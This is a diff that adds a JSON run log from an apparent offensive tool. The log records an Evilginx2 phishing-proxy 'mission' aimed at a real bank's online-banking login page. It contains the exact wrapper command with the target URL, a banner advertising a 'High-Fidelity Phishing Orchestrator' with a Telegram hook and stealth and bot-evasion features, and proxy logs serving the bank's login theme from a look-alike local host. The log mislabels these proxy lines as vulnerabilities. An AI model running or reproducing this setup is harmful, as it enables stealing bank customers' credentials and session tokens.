@@ -1,0 +1,46 @@
+{
+    "task_id": "evilginx2_1766839892",
+    "target": "https://online.bpi.com.ph/auth/realms/BPI/protocol/openid-connect/auth?response_type=code&client_id=bb-web-client&state=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV&redirect_uri=https%3A%2F%2Fonline.bpi.com.ph%2Flogin&scope=openid%20profile%20email%20offline_access%20api&code_challenge=DGMdRlURad5KByFyBJ4ivv9nAFQUBxFxoHlCONFgXG4&code_challenge_method=S256&nonce=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV",
+    "mission_type": "Manual EVILGINX2",
+    "started_at": "2025-12-28T04:51:32.153766",
+    "finished_at": "2025-12-28T04:57:10.363690",
+    "steps": [
+        {
+            "tool": "evilginx2",
+            "phase": "MANUAL",
+            "cmd": "python3 -u /Users/hades/Desktop/DissectX/src/infrastructure/tools/deployable_tools/evilginx_wrapper.py -t https://online.bpi.com.ph/auth/realms/BPI/protocol/openid-connect/auth?response_type=code&client_id=bb-web-client&state=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV&redirect_uri=https3A2F2Fonline.bpi.com.ph2Flogin&scope=openid20profile20email20offline_access20api&code_challenge=DGMdRlURad5KByFyBJ4ivv9nAFQUBxFxoHlCONFgXG4&code_challenge_method=S256&nonce=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV",
+            "status": "completed",
+            "output_snapshot": [
+                "\ud83d\udd77\ufe0f SPIDERMAN MODE ACTIVATED \ud83d\udd77\ufe0f",
+                "==============================",
+                "High-Fidelity Phishing Orchestrator",
+                "> Stealth Shield: ACTIVE",
+                "> Telegram Hook:  READY",
+                "> Bot Protection: MAX",
+                "[*] \ud83c\udfaf TARGET ACQUIRED: https://online.bpi.com.ph/auth/realms/BPI/protocol/openid-connect/auth?response_type=code&client_id=bb-web-client&state=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV&redirect_uri=https3A2F2Fonline.bpi.com.ph2Flogin&scope=openid20profile20email20offline_access20api&code_challenge=DGMdRlURad5KByFyBJ4ivv9nAFQUBxFxoHlCONFgXG4&code_challenge_method=S256&nonce=TWhqZmJDazhhOEFud341dH5NUG1DcWEwQkRVWkdKM1U1NFVyOVF4UUVWVUJV",
+                "[!] No deployment target (Local/VPS) set. Enabling fallback Tunneling...",
+                "[*] \ud83c\udf2a\ufe0f TUNNEL MODE: ACTIVE (TunnelTo)",
+                "[*] \ud83d\ude80 Initializing Infrastructure in parallel...",
+                "[*] \ud83e\uddf9 Cleaning up port 8080...",
+                "[*] \ud83e\uddf9 Cleaning up port 4300...",
+                "[-] Error: 'tunnelto' binary not found in PATH or common locations.",
+                "[!] Please install it via: brew install tunnelto",
+                "[-] Failed to establish tunnel. Falling back to local.",
+                "[*] \ud83c\udfe0 Local Mode: Using dissectx.local",
+                "==================================================",
+                "\ud83d\udee0\ufe0f  HOSTS FILE SYNCHRONIZATION",
+                "[!] NOT RUNNING AS ROOT. Manual update required.",
+                "--------------------------------------------------"
+            ]
+        }
+    ],
+    "vulnerabilities": [
+        "High-Fidelity Phishing Orchestrator",
+        "[-] Error: 'tunnelto' binary not found in PATH or common locations.",
+        "[EVILGINX-RAW] [04:52:58] [imp] [PROXY-DIAG] REQ: GET | HOST: dissectx.local | PATH: /auth/resources/9r9od/login/bpi-theme/img/warning.svg | FROM: 127.0.0.1",
+        "[EVILGINX-RAW] [04:52:58] [imp] [PROXY-DIAG] REQ: GET | HOST: dissectx.local | PATH: /auth/resources/9r9od/login/bpi-theme/img/warning.svg | FROM: 127.0.0.1",
+        "[EVILGINX-RAW] [04:53:15] [imp] [PROXY-DIAG] REQ: GET | HOST: dissectx.local | PATH: /auth/resources/9r9od/login/bpi-theme/img/warning.svg | FROM: 127.0.0.1"
+    ],
+    "exploits": [],
+    "summary": "Assessment complete. 5 vulnerabilities identified."
+}
